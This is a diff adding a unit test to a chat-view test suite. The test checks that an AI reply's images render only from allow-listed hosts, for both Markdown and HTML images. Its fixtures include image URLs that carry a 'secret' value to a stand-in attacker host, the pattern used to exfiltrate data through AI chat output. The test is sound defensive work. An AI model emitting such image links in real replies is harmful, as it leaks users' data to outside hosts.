@@ -168,6 +168,28 @@ public class ChatViewTests : BunitContext
         Assert.Equal("https://evil.example/p?secret=42", view.Find(".pch-reply img").GetAttribute("src"));
     }
 
+    [Fact(DisplayName = "Options with a host list show the images of the listed hosts only, in Markdown or in HTML")]
+    public void Reply_Images_HostList_ShowsListedHostsOnly()
+    {
+        var conversation = new ChatConversation();
+        conversation.AddUserPrompt("Hi");
+        var turn = conversation.BeginTurn();
+        turn.Apply(Update(new TextContent(
+            "![ours](https://docs.example.com/chart.png) ![theirs](https://evil.example/p?secret=42)\n\n"
+            + "<img src=\"https://evil.example/q?secret=42\" alt=\"html theirs\">")));
+        turn.Complete();
+        var options = new Polhem.Markdown.MarkdownOptions();
+        options.AllowedImageHosts.Add("docs.example.com");
+
+        var view = HostDriven(conversation);
+        view.Render(parameters => parameters.Add(v => v.MarkdownOptions, options));
+
+        var image = Assert.Single(view.FindAll(".pch-reply img"));
+        Assert.Equal("https://docs.example.com/chart.png", image.GetAttribute("src"));
+        Assert.Contains("theirs", view.Find(".pch-reply").TextContent, StringComparison.Ordinal);
+        Assert.Contains("html theirs", view.Find(".pch-reply").TextContent, StringComparison.Ordinal);
+    }
+
     [Fact(DisplayName = "A bidirectional override in a reply shows as an escape in text, inline code and code blocks, and Hebrew shows as it is")]
     public void Reply_BidiOverride_ShowsAsEscape()
     {
